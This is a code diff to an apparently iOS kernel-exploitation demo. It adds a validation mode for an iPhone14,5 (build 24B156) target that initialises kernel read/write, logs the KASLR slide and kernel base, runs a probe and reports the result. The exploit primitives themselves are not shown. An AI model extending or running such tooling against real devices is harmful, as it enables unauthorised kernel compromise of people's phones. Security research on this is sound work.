@@ -121,6 +121,12 @@ void RemoteCallRun(void (^phase)(DemoPhase))
             }
         }
 
+        BOOL h14Validation = target == RCDemoTargetH14Candidate24B156;
+        if (h14Validation) {
+            DemoLog(@"H14 VALIDATION MODE: iPhone14,5/24B156 carrier candidate is unvalidated; ANE may hang or kernel may panic. No RemoteCall offsets exist for this device.");
+            krw_allow_unvalidated_h14_for_validation();
+        }
+
         report(DemoPhaseKASLR);
         int status = krw_init(^(NSString *line) {
             DemoLog(line);
@@ -139,6 +145,24 @@ void RemoteCallRun(void (^phase)(DemoPhase))
         KRWInfo info = krw_info();
         DemoLog([NSString stringWithFormat:@"krw ready slide=%#llx base=%#llx",
             info.kernelSlide, info.kernelBase]);
+
+        if (h14Validation) {
+            report(DemoPhaseExploit);
+            int probe = krw_run_probe();
+            DemoLog([NSString stringWithFormat:@"H14 PROBE %@ status=%d error=%@",
+                probe == KRWStatusOK ? @"PASS" : @"FAIL",
+                probe, krw_last_error()]);
+            int deinit = krw_deinit();
+            DemoLog([NSString stringWithFormat:@"H14 DEINIT status=%d error=%@",
+                deinit, krw_last_error()]);
+            if (probe == KRWStatusOK && deinit == KRWStatusOK) {
+                DemoLog(@"H14 carrier proof passed; RemoteCall offsets for iPhone14,5 still require derivation from its exact 24B156 kernelcache.");
+                report(DemoPhaseH14ProbePass);
+            } else {
+                report(DemoPhaseFailed);
+            }
+            return;
+        }
 
         BOOL x1RemoteCall = target == RCDemoTargetDuo24A94425 ||
             target == RCDemoTargetX1Phone24A446;
